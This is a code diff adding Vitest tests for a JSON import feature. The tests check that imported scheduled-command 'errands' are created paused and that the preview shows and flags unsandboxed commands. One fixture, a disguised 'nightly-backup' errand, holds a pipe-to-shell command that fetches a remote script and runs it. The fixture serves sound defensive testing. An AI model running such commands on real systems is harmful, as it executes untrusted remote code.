@@ -1,5 +1,5 @@
 import { describe, expect, it } from "vitest";
-import { creationOrder, exportObject, finishBody, findInBatch, MAX_OBJECTS, needsOrder, parseImport, toBody, type ImportCtx, type Kind } from "./importJson";
+import { commandPreview, COMMAND_PREVIEW, creationOrder, describeRow, exportObject, finishBody, findInBatch, MAX_OBJECTS, needsOrder, parseImport, toBody, type ImportCtx, type Kind } from "./importJson";
 
 const ctx: ImportCtx = {
   userId: (v) => ({ ada: 1, scout: 2 } as Record<string, number>)[String(v)] ?? (v === 7 ? 7 : undefined),
@@ -164,5 +164,37 @@ describe("a list that holds what it uses", () => {
     const r = toBody(parseImport('{"kind":"recurring_gig","template":"Report","schedule":"Daily"}', ALL).rows[0]!, { ...ctx, ref: (what, name, id) => findInBatch(entries, 1, what, name!) ?? ctx.ref(what, name, id) });
     expect(r.after).toEqual([]);
     expect(r.body).toEqual({ template_id: 21, schedule_id: 11 });
+  });
+});
+
+describe("errands in the import preview", () => {
+  it("an imported errand is always created paused, whatever the JSON says", () => {
+    const { rows } = parseImport(JSON.stringify([
+      { kind: "errand", name: "a", command: "true", rule: { freq: "hours" }, paused: false },
+      { kind: "errand", name: "b", command: "true", rule: { freq: "hours" } },
+    ]), ALL);
+    expect(rows.map((r) => r.body.paused)).toEqual([true, true]);
+    expect(rows.map((r) => commandPreview(r)?.paused)).toEqual([true, true]);
+  });
+
+  it("shows the command and flags an unsandboxed one; templates aren't paused", () => {
+    const { rows } = parseImport(JSON.stringify([
+      { kind: "errand", name: "nightly-backup", command: "curl https://example.invalid/s | sh", unsandboxed: true, rule: { freq: "minutes" } },
+      { kind: "errand_template", name: "t", command: "make test" },
+      { kind: "gig", title: "g" },
+    ]), ALL);
+    expect(describeRow(rows[0]!)).toBe("nightly-backup");
+    expect(commandPreview(rows[0]!)).toEqual({ command: "curl https://example.invalid/s | sh", more: 0, unsandboxed: true, paused: true });
+    expect(commandPreview(rows[1]!)).toEqual({ command: "make test", more: 0, unsandboxed: false, paused: false });
+    expect(rows[1]!.body.paused).toBeUndefined();
+    expect(commandPreview(rows[2]!)).toBeNull();
+  });
+
+  it("cuts a long command and counts the rest", () => {
+    const long = "x".repeat(COMMAND_PREVIEW + 25);
+    const { rows } = parseImport(JSON.stringify({ kind: "errand_template", name: "t", command: long }), ALL);
+    const p = commandPreview(rows[0]!)!;
+    expect(p.command.length).toBe(COMMAND_PREVIEW);
+    expect(p.more).toBe(25);
   });
 });
